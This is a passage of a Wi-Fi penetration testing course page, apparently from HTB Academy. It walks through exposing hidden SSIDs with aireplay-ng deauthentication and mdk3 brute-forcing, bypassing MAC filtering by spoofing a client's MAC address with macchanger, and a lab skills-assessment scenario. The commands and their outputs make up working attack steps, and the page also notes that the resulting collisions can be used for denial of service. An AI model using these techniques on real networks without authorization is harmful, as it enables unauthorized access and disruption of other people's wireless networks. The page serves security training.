+    PID Name
+    559 NetworkManager
+    798 wpa_supplicant
+
+PHY     Interface       Driver          Chipset
+
+phy0    wlan0           rt2800usb       Ralink Technology, Corp. RT2870/RT3070
+                (mac80211 monitor mode vif enabled for [phy0]wlan0 on [phy0]wlan0mon)
+                (mac80211 station mode vif disabled for [phy0]wlan0)
+</code></pre></div><hr>
+<h4>Scanning WiFi Networks</h4>
+<p>We can use <code>airodump-ng</code> to scan for available wifi networks.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng -c 1 wlan0mon
+
+CH  1 ][ Elapsed: 0 s ][ 2024-05-21 20:45 
+
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+
+ B2:C1:3D:3B:2B:A1  -47   0        9        0    0   1   54   WPA2 CCMP   PSK  &lt;length: 12&gt;                                
+ D2:A3:32:13:29:D5  -28   0        9        0    0   1   54   WPA3 CCMP   SAE  &lt;length:  8&gt;                                
+ A2:FF:31:2C:B1:C4  -28   0        9        0    0   1   54   WPA2 CCMP   PSK  &lt;length:  4&gt;                                
+
+ BSSID              STATION            PWR   Rate    Lost    Frames  Notes  Probes
+
+ B2:C1:3D:3B:2B:A1  02:00:00:00:02:00  -29    0 -24      0        4   
+</code></pre></div><p>From the above output, we can see that there are three hidden SSIDs. The <code>&lt;length: x&gt;</code> notation indicates the length of the WiFi network name, where x represents the number of characters in the SSID.</p>
+<p>There are multiple ways to discover the name of a hidden SSID. If there are clients connected to the WiFi network, we can use <code>aireplay-ng</code> to send deauthentication requests to the client. When the client reconnects to the hidden SSID, <code>airodump-ng</code> will capture the request and reveal the SSID. However, deauthentication attacks do not work on <a href="https://github.com/aircrack-ng/aircrack-ng/issues/2539" target="_blank" rel="noopener noreferrer">WPA3</a> networks since WPA3 has 802.11w (Protected Management Frames, <a href="https://www.wi-fi.org/beacon/philipp-ebbecke/protected-management-frames-enhance-wi-fi-network-security" target="_blank" rel="noopener noreferrer">PMF</a>) which authenticates the deauthentication. In such cases, we can attempt a brute-force attack to determine the SSID name.</p>
+<hr>
+<h3 id="section-15-h3-1" class="anchored">Detecting Hidden SSID using Deauth</h3>
+<p>The first way to find a hidden SSID is to perform a deauthentication attack on the clients connected to the WiFi network, which allows us to capture the request when they reconnect. From the above <code>airodump-ng</code> scan, we observed that a client with the STATION ID <code>02:00:00:00:02:00</code> is connected to the BSSID <code>B2:C1:3D:3B:2B:A1</code>. Let's start the <code>airodump-ng</code> capture on channel <code>1</code> and use <code>aireplay-ng</code> to send deauthentication requests to the client.</p>
+<p>We should start sniffing our network on <code>channel 1</code> with airodump-ng.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng -c 1 wlan0mon
+</code></pre></div><p>In order to force the client to send a probe request, it needs to be disconnected. We can do this with aireplay-ng.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo aireplay-ng -0 10 -a B2:C1:3D:3B:2B:A1 -c 02:00:00:00:02:00 wlan0mon
+
+12:34:56  Waiting for beacon frame (BSSID: B2:C1:3D:3B:2B:A1) on channel `
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|60 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|57 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|61 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|60 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|59 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|58 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|58 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|58 ACKs]
+12:34:56  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:02:00] [ 11|55 ACKs]
+</code></pre></div><p>After sending the deauthentication requests using <code>aireplay-ng</code>, we should see the name of the hidden SSID appear in <code>airodump-ng</code> once the client reconnects to the WiFi network. This process leverages the re-association request, which contains the SSID name, and allows us to capture and identify the hidden SSID.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng -c 1 wlan0mon
+
+CH  1 ][ Elapsed: 0 s ][ 2024-05-21 20:45 
+
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+
+ B2:C1:3D:3B:2B:A1  -47   0        9        0    0   1   54   WPA2 CCMP   PSK  jacklighters
+
+ BSSID              STATION            PWR   Rate    Lost    Frames  Notes  Probes
+
+ B2:C1:3D:3B:2B:A1  02:00:00:00:02:00  -29    0 -24      0        4         jacklighters
+</code></pre></div><hr>
+<h3 id="section-15-h3-2" class="anchored">Bruteforcing Hidden SSID</h3>
+<p>Another way to discover a hidden SSID is to perform a brute-force attack. We can use a tool like <a href="https://github.com/charlesxsh/mdk3-master" target="_blank" rel="noopener noreferrer">mdk3</a> to carry out this attack. With mdk3, we can either provide a wordlist or specify the length of the SSID so the tool can automatically generate potential SSID names.</p>
+<p>Basic syntax for mdk3 is as following:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">mdk3 &lt;<span class="hljs-keyword">interface</span>&gt; &lt;<span class="hljs-symbol">test</span> <span class="hljs-symbol">mode</span>&gt; [<span class="hljs-symbol">test_</span> <span class="hljs-symbol">options</span>]
+</code></pre></div><p>The <code>p</code> test mode argument in mdk3 stands for Basic probing and ESSID Bruteforce mode. It offers the following options:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Option</strong></th>
+<th><strong>Description</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>-e</code></td>
+<td>Specify the SSID for probing.</td>
+</tr>
+<tr>
+<td><code>-f</code></td>
+<td>Read lines from a file for brute-forcing hidden SSIDs.</td>
+</tr>
+<tr>
+<td><code>-t</code></td>
+<td>Set the MAC address of the target AP.</td>
+</tr>
+<tr>
+<td><code>-s</code></td>
+<td>Set the speed (Default: unlimited, in Bruteforce mode: 300).</td>
+</tr>
+<tr>
+<td><code>-b</code></td>
+<td>Use full brute-force mode (recommended for short SSIDs only). This switch is used to show its help screen</td>
+</tr>
+</tbody>
+</table></div><h4>Bruteforcing all possible values</h4>
+<p>To bruteforce with all possible values, we can use <code>-b</code> as the <code>test_option</code> in mdk3. We can set the following options for it.</p>
+<ul>
+<li>upper case (u)</li>
+<li>digits (n)</li>
+<li>all printed (a)</li>
+<li>lower and upper case (c)</li>
+<li>lower and upper case plus numbers (m)</li>
+</ul>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo mdk3 wlan0mon p -b u -c 1 -t A2:FF:31:2C:B1:C4
+
+SSID Bruteforce Mode activated!
+
+
+channel set to: 1
+Waiting for beacon frame from target...
+
+
+SSID is hidden. SSID Length is: 4.
+Sniffer thread started
+
+Got response from A2:FF:31:2C:B1:C4, SSID: "WIFI"
+Last try was: WIFI
+</code></pre></div><h4>Bruteforcing using a Wordlist</h4>
+<p>To bruteforce using a wordlist we can use <code>-f</code> as the <code>test_option</code> in mdk3 followed by the location of the wordlist.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo mdk3 wlan0mon p -f /opt/wordlist.txt -t D2:A3:32:13:29:D5
+
+SSID Wordlist Mode activated!
+
+Waiting for beacon frame from target...
+Sniffer thread started
+
+SSID is hidden. SSID Length is: 8.
+
+Got response from D2:A3:32:1B:29:D5, SSID: "HTB-Wifi"
+</code></pre></div><p>With the new discovery of the SSIDs, if we had the PSK or were able to gather it through some means, we would be able to connect to the network in question. In the next section, we will dive into an additional basic control that access points might possess, which is MAC filtering (whitelisting).</p>
+<hr>
+<h2 id="section-15-h2-1" class="anchored">Moving On</h2>
+<p>In this section, we examined how to find hidden SSIDs using various methods, including deauthentication attacks and brute-forcing techniques. These methods revealed the processes and strategies for uncovering networks that are not openly visible, and provided a foundation for understanding network visibility and security.</p>
+<p>In the upcoming section, we will explore a different basic control bypass technique: bypassing MAC filtering. MAC filtering is a security measure used to permit or deny access to a network based on the MAC addresses of devices. By the end of this section, we will have a thorough understanding of MAC filtering, how to effectively bypass it, and how to apply these techniques in real-world scenarios for network security evaluations.</p>
+</div></section>
+<section class="lesson" id="section-16" data-section="16"><div class="lesson-kicker">Bagian 16</div><h1>Bypassing Mac Filtering<a class="anchor" href="#section-16" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Bypassing MAC filtering in Wi-Fi networks is a technique used to circumvent a basic security measure that many wireless routers implement. MAC filtering involves allowing only devices with specific MAC (Media Access Control) addresses to connect to the network. While this adds a layer of security by restricting access to known devices, it is not foolproof. Skilled individuals can exploit weaknesses in this system to gain unauthorized access. This process typically involves MAC address spoofing, where an attacker changes their device's MAC address to match an allowed device, thereby gaining access to the network.</p>
+<p>Suppose we're attempting to connect to a network with MAC filtering enabled. Knowing the password might not be sufficient if our MAC address is not authorized. Fortunately, we can usually overcome this obstacle through MAC spoofing, allowing us to bypass the filtering and gain access to the network.</p>
+<p>First, we would want to scout out our network with airodump-ng.</p>
+<h4>Scanning Available Wifi Networks</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon
+
+ CH  37 ][ Elapsed: 3 mins ][ 2024-05-18 22:14  ][ WPA handshake: 52:CD:8C:79:AD:87
+
+ BSSID              PWR  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+
+ 52:CD:8C:79:AD:87  -47      407      112    0   1   54   WPA2 CCMP   PSK  HTB-Wireless                              
+
+ BSSID              STATION            PWR   Rate    Lost    Frames  Notes  Probes
+
+ 52:CD:8C:79:AD:87  3E:48:72:B7:62:2A  -29    0 - 1     0        68         HTB-Wireless
+ 52:CD:8C:79:AD:87  2E:EB:2B:F0:3C:4D  -29    0 - 9     0        78  EAPOL  HTB-Wireless
+ 52:CD:8C:79:AD:87  1A:50:AD:5A:13:76  -29    0 - 1     0        88  EAPOL  HTB-Wireless
+ 52:CD:8C:79:AD:87  46:B6:67:4F:50:32  -29    0 -36     0        90  EAPOL  HTB-Wireless
+</code></pre></div><p>From the output, we can see that the ESSID <code>HTB-Wireless</code> is available on <code>channel 1</code> and has multiple clients connected to it. Suppose we have obtained the credentials for the <code>HTB-Wireless</code> WiFi network, with the password <code>Password123!!!!!!</code>. Despite having the correct login details, our connection attempts are thwarted by MAC filtering enforced by the network. This security measure restricts access to only authorized devices based on their MAC addresses. As a result, even with the correct password, our device is unable to establish a connection to the network.</p>
+<p>To bypass the MAC filtering, we can spoof our MAC address to match one of the connected clients. However, this approach often leads to collision events, as two devices with the same MAC address cannot coexist on the same network simultaneously.</p>
+<p>A more effective method would be to either forcefully disconnect the legitimate client through deauthentication attacks, thereby freeing up the MAC address for use, or to wait for the client to disconnect naturally. This strategy is particularly effective in "bring your own device" (BYOD) networks, where devices frequently connect and disconnect.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Occasionally, when configuring our MAC address to match that of a client or access point, we may encounter collision events at the data-link layer. This technique of bypassing MAC filtering is most effective when the client we're mimicking is not currently connected to our target network. However, there are instances where these collision events become advantageous to us, serving as a means of denial-of-service (DOS) attack. In the case of a <code>dual-band</code> or <code>multiple access point network</code>, we may be able to utilize a MAC address of a client connected to a separate access point within the same wireless infrastructure.</p>
+    </div>
+</div>
+<p>We can also check if there is a 5 GHz band available for the ESSID. If the 5 GHz band is available, we can attempt to connect to the network using that frequency, which would avoid collision events since most clients are connected to the 2.4 GHz band.</p>
+<h4>Scanning Networks Running on 5Ghz Band</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airodump-ng wlan0mon --band a
+
+ CH  48 ][ Elapsed: 3 mins ][ 2024-05-18 22:14  ][ WPA handshake: 52:CD:8C:79:AD:87
+
+ BSSID              PWR  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+
+ 52:CD:8C:79:AD:87  -28       11        0    0  48   54   WPA2 CCMP   PSK  HTB-Wireless-5G                              
+
+ BSSID              STATION            PWR   Rate    Lost    Frames  Notes  Probes
+
+ (not associated)   3E:48:72:B7:62:2A  -29    0 - 1     0        6          HTB-Wireless
+ (not associated)   2E:EB:2B:F0:3C:4D  -29    0 - 1     0        9          HTB-Wireless
+ (not associated)   1A:50:AD:5A:13:76  -29    0 - 1     0        7          HTB-Wireless
+ (not associated)   46:B6:67:4F:50:32  -29    0 - 1     0        12         HTB-Wireless
+</code></pre></div><p>From the above output, we can confirm that the ESSID <code>HTB-Wireless-5G</code> with the same BSSID is also operating on the <code>5 GHz</code> band. Since no clients are currently connected to the 5 GHz band, we can spoof our MAC address using tools such as <a href="https://github.com/alobbs/macchanger" target="_blank" rel="noopener noreferrer">macchanger</a> to match one of the clients connected to the 2.4 GHz band and connect to the 5 GHz network without any collision events.</p>
+<p>Before changing our MAC address, let's stop the monitor mode on our wireless interface.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo airmon-ng stop wlan0mon
+
+</code></pre></div><p><img class="md-image" src="../../assets/media/a1/a115909c1e8e8e4b.webp" alt="Wi-Fi menu showing networks: HTB-Wireless and HTB-Wireless-5G, with options for VPN Connections and enabling Wi-Fi." width="1600" height="713" loading="lazy" decoding="async" data-full="../../assets/media/a1/a115909c1e8e8e4b.webp" data-caption="Wi-Fi menu showing networks: HTB-Wireless and HTB-Wireless-5G, with options for VPN Connections and enabling Wi-Fi."></p>
+<p>Let's check our current MAC address before changing it. We can do this by running the following command in the terminal.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo macchanger wlan0
+
+Current MAC:   00:c0:ca:98:3e:e0 (ALFA, INC.)
+Permanent MAC: 00:c0:ca:98:3e:e0 (ALFA, INC.)
+</code></pre></div><p>As shown in the output, our Current MAC address and Permanent MAC address are <code>00:c0:ca:98:3e:e0</code>. Let's use <code>macchanger</code> to change our MAC address to match one of the clients connected to the 2.4 GHz network, specifically <code>3E:48:72:B7:62:2A</code>. This process involves disabling the <code>wlan0</code> interface, executing the <code>macchanger</code> command to adjust the MAC address, and finally reactivating the <code>wlan0</code> interface. Following these steps will effectively synchronize our device's MAC address with the specified client's address on the 2.4 GHz network.</p>
+<h4>Disable wlan0 interface</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 down
+</code></pre></div><h4>Change the MAC address</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo macchanger wlan0 -m 3E:48:72:B7:62:2A
+
+Current MAC:   00:c0:ca:98:3e:e0 (ALFA, INC.)
+Permanent MAC: 00:c0:ca:98:3e:e0 (ALFA, INC.)
+New MAC:       3e:48:72:b7:62:2a (unknown)
+</code></pre></div><h4>Enable wlan0 interface</h4>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo ifconfig wlan0 up
+</code></pre></div><p>After bringing the wlan0 interface back up, we can utilize the <code>ifconfig</code> command to confirm that our MAC address has indeed been modified. This step ensures that our device now adopts the new MAC address we specified earlier, aligning with the desired client's MAC address connected to the 2.4 GHz network.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ifconfig wlan0
+
+wlan0: flags=4099&lt;UP,BROADCAST,RUNNING,MULTICAST&gt;  mtu 1500
+        ether 3e:48:72:b7:62:2a  txqueuelen 1000  (Ethernet)
+        RX packets 0  bytes 0 (0.0 B)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 0  bytes 0 (0.0 B)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+</code></pre></div><p>Now that our MAC address has been changed to match one of the clients connected to the 2.4 GHz network, we can proceed to connect to the 5 GHz WiFi network named <code>HTB-Wireless-5G</code>. This can be done either through the graphical user interface (GUI) of the system's network manager or via the command line using tools like NetworkManager's command-line interface (nmcli).</p>
+<p><img class="md-image" src="../../assets/media/02/029296833f21b42b.webp" alt="Wi-Fi authentication prompt for network 'HTB-Wireless-5G' showing password entry field with 'Password123!!!!!!' and 'Show password' option." width="1600" height="713" loading="lazy" decoding="async" data-full="../../assets/media/02/029296833f21b42b.webp" data-caption="Wi-Fi authentication prompt for network 'HTB-Wireless-5G' showing password entry field with 'Password123!!!!!!' and 'Show password' option."></p>
+<p><img class="md-image" src="../../assets/media/e4/e4b6162f3f31f152.webp" alt="Notification showing 'Connection Established' to Wi-Fi network 'HTB-Wireless-5G' with option to dismiss message." width="1600" height="713" loading="lazy" decoding="async" data-full="../../assets/media/e4/e4b6162f3f31f152.webp" data-caption="Notification showing 'Connection Established' to Wi-Fi network 'HTB-Wireless-5G' with option to dismiss message."></p>
+<p>After successfully connecting to the 5 GHz network, we can verify the connection status by running the <code>ifconfig</code> command once more. This time, we should observe that a DHCP-assigned IP address has been allocated by the WiFi network.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ifconfig
+
+wlan0: flags=4163&lt;UP,BROADCAST,RUNNING,MULTICAST&gt;  mtu 1500
+        inet 192.168.2.73  netmask 255.255.255.0  broadcast 192.168.0.255
+        ether 2e:87:ba:cf:b7:53  txqueuelen 1000  (Ethernet)
+        RX packets 565  bytes 204264 (199.4 KiB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 32  bytes 4930 (4.8 KiB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+</code></pre></div><p>Once connected to the WiFi network, we can scan for other clients connected to the same network within the IP range.</p>
+<hr>
+<h2 id="section-16-h2-1" class="anchored">Closing Thoughts</h2>
+<p>Wi-Fi penetration testing is a critical skill for assessing and improving network security. The basics we’ve covered in this module provide a strong starting point. We explored how to connect to Wi-Fi networks using both GUI and CLI, use the aircrack-ng suite to perform different attacks, and discover hidden SSIDs. Additionally, we discussed changing interface modes, adjusting signal strength and frequencies, and bypassing MAC filters to overcome access restrictions. These tools and techniques offer a solid introduction to wireless security, setting the stage for deeper exploration and advanced skills.</p>
+<p>Mastering these fundamentals will empower you to not only identify vulnerabilities but also to take proactive steps in securing Wi-Fi networks. As you continue exploring, remember that each network presents unique challenges, and honing your skills through practice is the best way to stay ahead in this dynamic field. Keep pushing the boundaries, and soon, more advanced techniques will become second nature.</p>
+</div></section>
+<section class="lesson" id="section-17" data-section="17"><div class="lesson-kicker">Bagian 17</div><h1>Wi-Fi Penetration Testing Basics - Skills Assessment<a class="anchor" href="#section-17" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-17-h2-1" class="anchored">Scenario</h2>
+<hr>
+<p>The CISO of our client, <code>GamerZone Studios</code>, recently attended a cybersecurity conference where they participated in an intro to attacking WiFi devices. Given the company's reliance on wireless networks for game development, testing, and daily operations, the CISO is concerned about potential vulnerabilities and security misconfigurations in their WiFi infrastructure. He has requested our team to conduct a thorough penetration test on their WiFi networks, focusing on identifying and exploiting any weaknesses that could jeopardize their wireless security. Our task is to map out the available wireless networks, identify hidden SSIDs, and test for vulnerabilities in their encryption, configuration, and client interactions.</p>
+<p>Your objective is to uncover any flaws that could be exploited to gain unauthorized access or disrupt the network, ensuring <code>GamerZone Studios</code> can address these issues promptly and maintain a secure wireless environment.</p>
+<p>Harness the WiFi attack techniques you learned in this module to disclose all of the security vulnerabilities.</p>
+<hr>
+<div class="alert alert-primary fade show" role="alert">
+	<i class="mdi mdi-information-outline mr-2"></i> Note: Please wait for 2 minutes after the target spawn to connect
+</div>
+<br>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">17 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Wi-Fi Penetration Testing Basics Overview</span></a></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>802.11 Frames and Types</span></a></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>The Connection Cycle</span></a></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Authentication Methods</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Moving On</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Wi-Fi Interfaces</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Moving On</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Interface Modes</span></a></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Introduction to Aircrack-ng</span></a></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Airmon-ng</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Moving On</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>Airodump-ng</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Moving On</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Airgraph-ng</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">Moving On</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Aireplay-ng</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Moving On</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Airdecap-ng</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Moving On</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Aircrack-ng</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">Moving On</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Connecting to Wi-Fi Networks</span></a><ol class="toc-sub"><li><a href="#section-14-h2-1" data-toc-link="section-14-h2-1">Using GUI</a></li><li><a href="#section-14-h2-2" data-toc-link="section-14-h2-2">Using CLI</a></li><li><a href="#section-14-h2-3" data-toc-link="section-14-h2-3">Moving On</a></li></ol></li><li><a href="#section-15" data-toc-link="section-15"><span class="toc-num">15</span><span>Finding Hidden SSIDs</span></a><ol class="toc-sub"><li><a href="#section-15-h2-1" data-toc-link="section-15-h2-1">Moving On</a></li></ol></li><li><a href="#section-16" data-toc-link="section-16"><span class="toc-num">16</span><span>Bypassing Mac Filtering</span></a><ol class="toc-sub"><li><a href="#section-16-h2-1" data-toc-link="section-16-h2-1">Closing Thoughts</a></li></ol></li><li><a href="#section-17" data-toc-link="section-17"><span class="toc-num">17</span><span>Wi-Fi Penetration Testing Basics - Skills Assessment</span></a><ol class="toc-sub"><li><a href="#section-17-h2-1" data-toc-link="section-17-h2-1">Scenario</a></li></ol></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../wi-fi-password-cracking-techniques/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Wi-Fi Password Cracking Techniques</strong></a>
+  <a class="module-nav-link next" href="../wi-fi-penetration-testing-tools-and-techniques/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Wi-Fi Penetration Testing Tools and Techniques</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
